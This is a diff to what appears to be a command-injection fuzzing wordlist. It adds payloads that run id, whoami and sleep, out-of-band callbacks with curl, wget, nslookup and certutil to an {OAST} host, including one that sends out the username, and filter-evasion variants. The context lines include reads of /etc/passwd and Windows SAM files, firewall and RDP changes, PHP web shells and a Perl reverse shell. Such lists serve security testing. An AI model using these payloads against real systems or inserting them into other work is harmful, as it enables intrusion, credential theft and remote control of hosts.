@@ -4,6 +4,7 @@
 " whoami
 " | whoami
 " || whoami
+"$(id)"
 "%0aecho$IFSBJURAW$((1%2B97))$(echo$IFSBJURAW)BJURAW
 "%0aecho$IFSBPLBPT$((48%2B38))$(echo$IFSBPLBPT)BPLBPT&
 "%0aecho$IFSCOKBAQ$((26%2B6))$(echo$IFSCOKBAQ)COKBAQ%5C%5C
@@ -256,6 +257,7 @@
 "&echo%20TFMDGN$((33%2B82))$(echo%20TFMDGN)TFMDGN%27
 "&echo%20TRMPTD$((48%2B23))$(echo%20TRMPTD)TRMPTD\
 "&echo%20YMCHJB$((38%2B99))$(echo%20YMCHJB)YMCHJB%5C%5C
+"&whoami&"
 "'
 ");}print(`echo%20CKSIUK\necho%20$((45%2B4))\necho%20CKSIUK\necho%20CKSIUK`)%3B%25252523CKSIUK
 ");}print(`echo%20DKLYZK;echo%20$((5%2B95));echo%20DKLYZK;echo%20DKLYZK`)%3B%2523DKLYZK
@@ -370,6 +372,12 @@
 ";echo%20OFZRPB$((30%2B95))$(echo%20OFZRPB)OFZRPB//
 ";echo%20QBISFH$((85%2B18))$(echo%20QBISFH)QBISFH|
 ";echo%20QNIOIG$((45%2B76))$(echo%20QNIOIG)QNIOIG%27
+";id
+";id #
+";nslookup {OAST};"
+";sleep 5
+";sleep 5 #
+"`sleep 5`"
 "echo$IFSBYGLDF$((54%2B66))$(echo$IFSBYGLDF)BYGLDF%27
 "echo$IFSETATEF$((80%2B79))$(echo$IFSETATEF)ETATEF//
 "echo$IFSGOPZNT$((61%2B76))$(echo$IFSGOPZNT)GOPZNT&
@@ -454,6 +462,7 @@
 "||echo%20TABSEM$((52%2B6))$(echo%20TABSEM)TABSEM'
 "||echo%20TNFYTM$((72%2B96))$(echo%20TNFYTM)TNFYTM&
 "||echo%20VKPFAP$((92%2B94))$(echo%20VKPFAP)VKPFAP"
+$(Start-Sleep 5)
 $(`cat /etc/passwd`)
 $(`curl https://crowdshield.com/.testing/rce_vuln.txt?req=22jjffjbn`)
 $(`dir`)
@@ -462,10 +471,16 @@ $(`type C:\boot.ini`)
 $(`wget https://crowdshield.com/.testing/rce_vuln.txt?req=22jjffjbn`)
 $(`wget https://crowdshield.com/.testing/rce_vuln.txt`)
 $(`whoami`)
-$(ls)
+$(curl {OAST})
+$(id)
+$(nslookup {OAST})
+$(sleep 5)
+$(uname)
+$(whoami)
 $;/usr/bin/id
 ${@print("RCEVulnerable")}
 ${@print(system($_SERVER['HTTP_USER_AGENT']))}
+${@system("id")}
 ${exec(print(`echo%20AOJPQW\necho%20$((18%2B92))\necho%20AOJPQW\necho%20AOJPQW`)%3B%25252529%2525257DAOJPQW
 ${exec(print(`echo%20ASBMQM;echo%20$((65%2B46));echo%20ASBMQM;echo%20ASBMQM`)%3B%2523ASBMQM
 ${exec(print(`echo%20BDBPSZ;echo%20$((87%2B50));echo%20BDBPSZ;echo%20BDBPSZ`)%3BBDBPSZ
@@ -1269,11 +1284,11 @@ ${system(print(`echo%20ZYLUET`.`echo%20$((5%2B56))`.`echo%20ZYLUET`.`echo%20ZYLU
 %0Acat%20/etc/passwd
 %0Aid
 %0Aid%0A
-%0Als
 %0a
 %0a id %0a
 %0a ping -i 30 127.0.0.1 %0a
 %0a%0d
+%0a%0did
 %0aecho$IFSAPAMDC$((36%2B45))$(echo$IFSAPAMDC)APAMDC'
 %0aecho$IFSBFBVGP$((41%2B59))$(echo$IFSBFBVGP)BFBVGP%27
 %0aecho$IFSBNKFRX$((81%2B19))$(echo$IFSBNKFRX)BNKFRX"
@@ -1414,6 +1429,13 @@ ${system(print(`echo%20ZYLUET`.`echo%20$((5%2B56))`.`echo%20ZYLUET`.`echo%20ZYLU
 %0aecho%20YZOZQS$((66%2B37))$(echo%20YZOZQS)YZOZQS\
 %0aecho%20ZNOLCP$((67%2B83))$(echo%20ZNOLCP)ZNOLCP|
 %0aecho%20ZWEWEE$((81%2B57))$(echo%20ZWEWEE)ZWEWEE%5C%5C
+%0aid
+%0aid%0a
+%0anslookup {OAST}
+%0asleep 5
+%0asleep${IFS}5
+%0d%0aid
+%0d%0asleep 5
 %2 -n 21 127.0.0.1||`ping -c 21 127.0.0.1` #' |ping -n 21 127.0.0.1||`ping -c 21 127.0.0.1` #\" |ping -n 21 127.0.0.1
 %20$(echo%20SYCGSY%20>%20SYCGSY.txt)
 %20echo%20AGJORR$((30%2B64))$(echo%20AGJORR)AGJORR%2F%2F
@@ -4341,6 +4363,9 @@ ${system(print(`echo%20ZYLUET`.`echo%20$((5%2B56))`.`echo%20ZYLUET`.`echo%20ZYLU
 %26echo%20YYWLTQ$((61%2B71))$(echo%20YYWLTQ)YYWLTQ"
 %26echo%20ZPAVCI$((24%2B53))$(echo%20ZPAVCI)ZPAVCI//
 %26echo%20ZPNTLA$((40%2B1))$(echo%20ZPNTLA)ZPNTLA%26
+%26id
+%26sleep 5
+%26whoami
 %27%0A%20str%3D%24%28echo%20BXLXVP%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%201%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%22
 %27%0A%20str%3D%24%28echo%20BXLXVP%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%202%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%22
 %27%0A%20str%3D%24%28echo%20BXLXVP%29%0A%20str1%3D%24%7B%23str%7D%0A%20if%20%5B%203%20-ne%20%24%7Bstr1%7D%20%5D%0A%20then%20sleep%200%0A%20else%20sleep%201%0A%20fi%20%22
@@ -5979,6 +6004,8 @@ ${system(print(`echo%20ZYLUET`.`echo%20$((5%2B56))`.`echo%20ZYLUET`.`echo%20ZYLU
 %3Becho%20YLZHIS$((5%2B69))$(echo%20YLZHIS)YLZHIS"
 %3Becho%20YORHEJ$((41%2B36))$(echo%20YORHEJ)YORHEJ%7C
 %3Becho%20ZUILRB$((40%2B52))$(echo%20ZUILRB)ZUILRB&
+%3Bid
+%3Bsleep 5
 %7C%20%5B%201%20-ne%20%24%28echo%20AJEWOJ%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20%27
 %7C%20%5B%201%20-ne%20%24%28echo%20ANNQCK%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20
 %7C%20%5B%201%20-ne%20%24%28echo%20AWKJGV%20%7C%20tr%20-d%20%27%5Cn%27%20%7C%20wc%20-c%29%20%5D%20%7C%7C%20sleep%201%20
@@ -6893,6 +6920,8 @@ ${system(print(`echo%20ZYLUET`.`echo%20$((5%2B56))`.`echo%20ZYLUET`.`echo%20ZYLU
 %7Cecho%20YPOSVR$((24%2B62))$(echo%20YPOSVR)YPOSVR"
 %7Cecho%20YUWHXN$((65%2B16))$(echo%20YUWHXN)YUWHXN%5C%5C
 %7Cecho%20YZLKYH$((87%2B98))$(echo%20YZLKYH)YZLKYH
+%7Cid
+%7Csleep 5
 &
 & curl http://crowdshield.com/.testing/rce.txt
 & dir
@@ -6919,12 +6948,16 @@ ${system(print(`echo%20ZYLUET`.`echo%20$((5%2B56))`.`echo%20ZYLUET`.`echo%20ZYLU
 & net view
 & netsh firewall set opmode disable
 & netstat -an
+& nslookup %USERNAME%.{OAST} &
 & perl -e 'print "X"x16096'
 & perl -e 'print "X"x2048'
 & perl -e 'print "X"x4096'
 & phpinfo()
 & ping -i 30 127.0.0.1 &
 & ping -n 30 127.0.0.1 &
+& ping -n 6 127.0.0.1 &
+& powershell -c Start-Sleep 5 &
+& powershell -c iwr http://{OAST} &
 & pwd
 & reg add "HKLM\System\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections /t REG_DWORD /d 0 /f
 & sleep 1
@@ -6937,10 +6970,12 @@ ${system(print(`echo%20ZYLUET`.`echo%20$((5%2B56))`.`echo%20ZYLUET`.`echo%20ZYLU
 & systeminfo
 & type %SYSTEMROOT%\repair\SAM
 & type %SYSTEMROOT%\repair\SYSTEM
+& type %SYSTEMROOT%\win.ini
 & type C:\WINNT\repair\SAM
 & type C:\Windows\repair\SAM
 & type C:\Windows\repair\SYSTEM
 & uname -a
+& ver
 & wget http://crowdshield.com/.testing/rce.txt
 & whoami
 &%20echo%20KETLTE$((63%2B93))$(echo%20KETLTE)KETLTE
@@ -7135,8 +7170,14 @@ ${system(print(`echo%20ZYLUET`.`echo%20$((5%2B56))`.`echo%20ZYLUET`.`echo%20ZYLU
 &&echo%20YLPPIG$((46%2B74))$(echo%20YLPPIG)YLPPIG&
 &&echo%20ZVYTEU$((90%2B87))$(echo%20ZVYTEU)ZVYTEU'
 &&id
-&&ls;
+&&nslookup {OAST}
+&&sleep 5
+&&sleep${IFS}5
 &&type C:\\boot.ini
+&&whoami
+&certutil -urlcache -f http://{OAST}/ x&
+&dir
+&echo %USERNAME%
 &echo$IFSAKVCNQ$((27%2B21))$(echo$IFSAKVCNQ)AKVCNQ%22
 &echo$IFSASNAHP$((25%2B52))$(echo$IFSASNAHP)ASNAHP//
 &echo$IFSASRUTA$((40%2B74))$(echo$IFSASRUTA)ASRUTA%26
@@ -7279,16 +7320,23 @@ ${system(print(`echo%20ZYLUET`.`echo%20$((5%2B56))`.`echo%20ZYLUET`.`echo%20ZYLU
 &echo%20ZCQYVF$((95%2B44))$(echo%20ZCQYVF)ZCQYVF%22
 &echo%20ZJVXWJ$((77%2B27))$(echo%20ZJVXWJ)ZJVXWJ"
 &echo%20ZMZTLJ$((97%2B61))$(echo%20ZMZTLJ)ZMZTLJ%26
-&ls;
-&lt;!--#exec%20cmd=&quot;/bin/cat%20/etc/passwd&quot;--&gt;
-&lt;!--#exec%20cmd=&quot;/bin/cat%20/etc/shadow&quot;--&gt;
-&lt;!--#exec%20cmd=&quot;/usr/bin/id;--&gt;
+&id
+&nslookup {OAST}&
+&ping -c 6 127.0.0.1&
+&ping -n 1 {OAST}&
+&set
+&sleep 5
+&sleep 5&'\"`0&sleep 5&`'
+&timeout /T 5&
+&whoami
 '
 ' & whoami
 ' && whoami
 ' whoami
 ' || whoami
 '"
+'$(id)'
+'$(sleep 5)'
 '%0aecho$IFSCSOREC$((72%2B24))$(echo$IFSCSOREC)CSOREC%27
 '%0aecho$IFSDENYJC$((91%2B76))$(echo$IFSDENYJC)DENYJC
 '%0aecho$IFSEPGLGV$((67%2B48))$(echo$IFSEPGLGV)EPGLGV'
@@ -7541,6 +7589,7 @@ ${system(print(`echo%20ZYLUET`.`echo%20$((5%2B56))`.`echo%20ZYLUET`.`echo%20ZYLU
 '&echo%20WHEUEX$((35%2B4))$(echo%20WHEUEX)WHEUEX\
 '&echo%20WHTJDF$((87%2B5))$(echo%20WHTJDF)WHTJDF%7C
 '&echo%20XYOEXK$((74%2B11))$(echo%20XYOEXK)XYOEXK&
+'&whoami&'
 ');}print(`echo%20BHUVJI\necho%20$((10%2B13))\necho%20BHUVJI\necho%20BHUVJI`)%3BBHUVJI
 ');}print(`echo%20BQJSKG;echo%20$((72%2B76));echo%20BQJSKG;echo%20BQJSKG`)%3B%2523BQJSKG
 ');}print(`echo%20DEXNOX\necho%20$((69%2B36))\necho%20DEXNOX\necho%20DEXNOX`)%3B%25252529%2525257DDEXNOX
@@ -7626,6 +7675,7 @@ ${system(print(`echo%20ZYLUET`.`echo%20$((5%2B56))`.`echo%20ZYLUET`.`echo%20ZYLU
 '.print(`echo%20XYCPFN\necho%20$((60%2B62))\necho%20XYCPFN\necho%20XYCPFN`)%3BXYCPFN
 '.print(`echo%20YBQGFX%0aecho%20$((90%2B18))%0aecho%20YBQGFX%0aecho%20YBQGFX`)%3B%252523YBQGFX
 '; whoami
+';__import__('os').system('sleep 5');'
 ';echo$IFSHXTARE$((60%2B40))$(echo$IFSHXTARE)HXTARE
 ';echo$IFSIYVDAV$((58%2B88))$(echo$IFSIYVDAV)IYVDAV"
 ';echo$IFSJNEQYI$((45%2B53))$(echo$IFSJNEQYI)JNEQYI
@@ -7654,7 +7704,14 @@ ${system(print(`echo%20ZYLUET`.`echo%20$((5%2B56))`.`echo%20ZYLUET`.`echo%20ZYLU
 ';echo%20PYZNPF$((23%2B64))$(echo%20PYZNPF)PYZNPF&
 ';echo%20RHFTCS$((28%2B7))$(echo%20RHFTCS)RHFTCS%22
 ';echo%20YDSNXZ$((29%2B43))$(echo%20YDSNXZ)YDSNXZ//
+';id
+';id #
+';nslookup {OAST};'
 ';phpinfo();//
+';require('child_process').execSync('sleep 5');'
+';sleep 5
+';sleep 5 #
+';|id
 'echo$IFSATMXIQ$((94%2B83))$(echo$IFSATMXIQ)ATMXIQ%5C%5C
 'echo$IFSEOXXHA$((67%2B86))$(echo$IFSEOXXHA)EOXXHA'
 'echo$IFSFMBTIT$((34%2B36))$(echo$IFSFMBTIT)FMBTIT%2F%2F
@@ -7849,6 +7906,17 @@ ${system(print(`echo%20ZYLUET`.`echo%20$((5%2B56))`.`echo%20ZYLUET`.`echo%20ZYLU
 )print(`echo%20YIXKKR;echo%20$((83%2B25));echo%20YIXKKR;echo%20YIXKKR`)%3B.%2527YIXKKR
 )print(`echo%20YKQUFP\necho%20$((94%2B91))\necho%20YKQUFP\necho%20YKQUFP`)%3B.%25252522YKQUFP
 *; ls -lhtR /var/www/
+--checkpoint=1 --checkpoint-action=exec=sleep 5
+--help
+--output=/dev/null
+--upload-pack=sleep 5
+--use-compress-program=id
+--version
+-exec sleep 5 ;
+-h
+-o /dev/null
+-oProxyCommand=nslookup {OAST}
+-oProxyCommand=sleep 5
 /*$(sleep 5)`sleep 5``*/-sleep(5)-'/*$(sleep 5)`sleep 5` #*/-sleep(5)||'"||sleep(5)||"/*`*/
 /index.html|id|
 1;sleep${IFS}9;#${IFS}';sleep${IFS}9;#${IFS}";sleep${IFS}9;#${IFS}
@@ -7863,7 +7931,6 @@ ${system(print(`echo%20ZYLUET`.`echo%20$((5%2B56))`.`echo%20ZYLUET`.`echo%20ZYLU
 ; echo "<?php system($_GET['cmd']); ?>" > cmd.php
 ; echo "<?php system('dir $_GET['dir']'); ?>" > dir.php
 ; echo "use Socket;$i="192.168.16.151";$p=443;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">;S");open(STDOUT,">;S");open(STDERR,">;S");exec("/bin/sh -i");};" > rev.pl
-; id
 ; ifconfig
 ; ipconfig /all
 ; ls -l /
@@ -7901,9 +7968,26 @@ ${system(print(`echo%20ZYLUET`.`echo%20$((5%2B56))`.`echo%20ZYLUET`.`echo%20ZYLU
 ; uname -a
 ; wget https://crowdshield.com/.testing/rce_vuln.txt
 ; whoami
+;$(id)
+;$(sleep 5)
+;$@id
 ;${@print(md5(RCEVulnerable))};
-;/usr/bin/id\n
+;${PATH:0:1}usr${PATH:0:1}bin${PATH:0:1}id
+;/???/??n/?d
+;/???/sl??p 5
+;/bin/i?
+;/usr/bin/id
 ;/usr/bin/id|
+;Start-Sleep -s 5
+;`id`
+;`sleep 5`
+;cat$IFS/etc/passwd
+;cat${IFS}/etc/passwd
+;cat</etc/passwd
+;curl http://{OAST}/
+;curl http://{OAST}/$(whoami)
+;curl${IFS}{OAST}
+;dig {OAST}
 ;echo '<script>alert(1)</script>'
 ;echo$IFSAQHLIY$((38%2B77))$(echo$IFSAQHLIY)AQHLIY%2F%2F
 ;echo$IFSBFZZSW$((3%2B5))$(echo$IFSBFZZSW)BFZZSW%5C%5C
@@ -8046,19 +8130,40 @@ ${system(print(`echo%20ZYLUET`.`echo%20$((5%2B56))`.`echo%20ZYLUET`.`echo%20ZYLU
 ;echo%20YUCTUM$((64%2B59))$(echo%20YUCTUM)YUCTUM%22
 ;echo%20ZIRSUJ$((79%2B94))$(echo%20ZIRSUJ)ZIRSUJ|
 ;echo%20ZQUXYY$((11%2B19))$(echo%20ZQUXYY)ZQUXYY%26
+;host {OAST}
+;i""d
+;i''d
+;i\d
 ;id
+;id #
+;id%00
 ;id;
 ;id\n
 ;id|
-;ls
 ;netstat -a;
+;nslookup $(whoami).{OAST}
+;nslookup {OAST}
+;nslookup${IFS}{OAST}
 ;phpinfo()
 ;phpinfo();//
-;system('/usr/bin/id')
+;ping -c 1 {OAST}
+;ping -c 6 127.0.0.1
+;s''leep 5
+;sl\eep 5
+;sleep 5
+;sleep 5 #
+;sleep${IFS}5
+;sleep${IFS}5;#
 ;system('cat%20/etc/passwd')
 ;system('id')
+;uname -a
 ;uname;
+;wget http://{OAST}/
+;whoami
 ;{$_GET["cmd"]}
+;{cat,/etc/passwd}
+;{id,}
+;{sleep,5}
 ;|/usr/bin/id|
 <!--#exec cmd="/bin/cat /etc/passwd"-->
 <!--#exec cmd="/bin/cat /etc/shadow"-->
@@ -8071,11 +8176,10 @@ ${system(print(`echo%20ZYLUET`.`echo%20$((5%2B56))`.`echo%20ZYLUET`.`echo%20ZYLU
 <?php system("sleep 5");?>
 <?php system("wget https://crowdshield.com/.testing/rce_vuln.txt?method=phpsystem_get");?>
 <?php system("wget https://crowdshield.com/.testing/rce_vuln.txt?req=jdfj2jc");?>
+<?php system('id'); ?>
 \n
 \n/bin/ls -al\n
-\n/usr/bin/id;
 \n/usr/bin/id\n
-\n/usr/bin/id|
 \n\033[2curl http://135.23.158.130/.testing/term_escape.txt?vuln=1?user=\`whoami\`
 \n\033[2wget http://135.23.158.130/.testing/term_escape.txt?vuln=2?user=\`whoami\`
 \necho INJECTX\nexit\n\033[2Acurl https://crowdshield.com/.testing/rce_vuln.txt\n
@@ -8086,31 +8190,29 @@ ${system(print(`echo%20ZYLUET`.`echo%20$((5%2B56))`.`echo%20ZYLUET`.`echo%20ZYLU
 \nid|
 \r
 \r\n
+^&whoami
+__import__('os').popen('id').read()
 `
-`/usr/bin/id`
 `id`
-`ls`
+`id`#
+`nslookup \`whoami\`.{OAST}`
+`nslookup {OAST}`
 `ping 127.0.0.1`
-a);/usr/bin/id
-a);/usr/bin/id;
-a);/usr/bin/id|
+`sleep 5`
+`whoami`
+a$(id)b
+a$(sleep 5)b
 a);id
-a);id;
-a);id|
-a)|/usr/bin/id
-a)|/usr/bin/id;
+a);sleep 5
 a)|id
-a)|id;
-a;/usr/bin/id
-a;/usr/bin/id;
-a;/usr/bin/id|
 a;id
 a;id;
 a;id\n
 a;id|
-a|/usr/bin/id
+a;sleep 5
 a|id
 a|id|
+a|sleep 5
 cat /etc/hosts
 cat /etc/passwd
 curl https://crowdshield.com/.testing/rce_vuln.txt
@@ -8334,6 +8436,7 @@ print(`echo%20XWPSAV%0aecho%20$((22%2B11))%0aecho%20XWPSAV%0aecho%20XWPSAV`)%3B%
 print(`echo%20ZHAWPM;echo%20$((18%2B57));echo%20ZHAWPM;echo%20ZHAWPM`)%3B%2529%257DZHAWPM
 pwd
 reg add "HKLM\System\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections /t REG_DWORD /d 0 /f
+require('child_process').execSync('id')
 route
 sleep 1
 sleep 10
@@ -8345,8 +8448,8 @@ system('cat config.php');
 system('curl https://crowdshield.com/.testing/rce_vuln.txt')
 system('curl https://crowdshield.com/.testing/rce_vuln.txt?req=22fd2wdf')
 system('curl https://sn1persecurity.com/.testing/rce_vuln.txt');
-system('curl https://xerosecurity.com/.testing/rce_vuln.txt');
 system('echo XXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX')
+system('id');
 system('ls')
 system('pwd')
 system('pwd');
@@ -8354,7 +8457,6 @@ system('sleep 5')
 system('sleep 5');
 system('wget https://crowdshield.com/.testing/rce_vuln.txt?req=22fd2w23')
 system('wget https://sn1persecurity.com/.testing/rce_vuln.txt');
-system('wget https://xerosecurity.com/.testing/rce_vuln.txt');
 system('whoami')
 system('whoami');
 systeminfo
@@ -8386,8 +8488,10 @@ whoami
 {${sleep(20)}}
 {${sleep(3)}}
 {${sleep(hexdec(dechex(20)))}}
+{${system(id)}}
 {% For c in [1,2,3]%} {{c, c, c}} {% endfor%}
 {1} + {1}
+{nslookup,{OAST}}
 {{ get_user_file("/etc/hosts") }}
 {{ get_user_file("/etc/passwd") }}
 {{ get_user_file("C:\boot.ini") }}
@@ -8441,14 +8545,15 @@ whoami
 | type C:\WINNT\repair\SAM
 | type C:\Windows\repair\SAM
 | type C:\Windows\repair\SYSTEM
+| type C:\Windows\win.ini
 | uname -a
 | wget http://crowdshield.com/.testing/rce.txt
 | whoami
 |%20echo%20DLVBOK$((16%2B62))$(echo%20DLVBOK)DLVBOK
 |%20echo%20USBVMG$((4%2B90))$(echo%20USBVMG)USBVMG
-|/bin/ls -al
 |/usr/bin/id
-|/usr/bin/id|
+|cat /etc/hostname
+|curl {OAST}
 |echo$IFSAMCJYH$((20%2B48))$(echo$IFSAMCJYH)AMCJYH%5C%5C
 |echo$IFSBHTKLO$((25%2B57))$(echo$IFSBHTKLO)BHTKLO\
 |echo$IFSBTKIBL$((76%2B11))$(echo$IFSBTKIBL)BTKIBL"
@@ -8592,11 +8697,19 @@ whoami
 |echo%20YSISTZ$((83%2B82))$(echo%20YSISTZ)YSISTZ%2F%2F
 |echo%20ZZWTRH$((46%2B12))$(echo%20ZZWTRH)ZZWTRH//
 |id
-|id;
+|id%00
 |id|
-|ls;
-|nid\n
-|usr/bin/id\n
+|nslookup {OAST}
+|ping -c 6 127.0.0.1
+|ping -n 6 127.0.0.1
+|ping -n 6 127.0.0.1||`ping -c 6 127.0.0.1` #' |ping -n 6 127.0.0.1||`ping -c 6 127.0.0.1` #" |ping -n 6 127.0.0.1
+|powershell Start-Sleep -s 5
+|sleep 5
+|sleep${IFS}5
+|timeout /T 5
+|ver
+|wget -q -O- {OAST}
+|whoami
 ||
 || perl -e 'print "X"x16096'
 || perl -e 'print "X"x4096'
@@ -8606,8 +8719,6 @@ whoami
 || sleep 15
 || system('curl https://crowdshield.com/.testing/rce_vuln.txt');
 || system('sleep 5');
-||/usr/bin/id;
-||/usr/bin/id|
 ||echo$IFSANCXJL$((61%2B40))$(echo$IFSANCXJL)ANCXJL//
 ||echo$IFSAOIEWW$((12%2B22))$(echo$IFSAOIEWW)AOIEWW%2F%2F
 ||echo$IFSBCZPXJ$((39%2B35))$(echo$IFSBCZPXJ)BCZPXJ%27
@@ -8748,4 +8859,8 @@ whoami
 ||echo%20ZSBSMD$((90%2B5))$(echo%20ZSBSMD)ZSBSMD//
 ||echo%20ZSEPNF$((89%2B60))$(echo%20ZSEPNF)ZSEPNF'
 ||echo%20ZZJQZV$((83%2B59))$(echo%20ZZJQZV)ZZJQZV//
-||ls;
+||id
+||nslookup {OAST}
+||sleep 5
+||sleep 5||"||sleep 5||'||sleep 5||
+||whoami
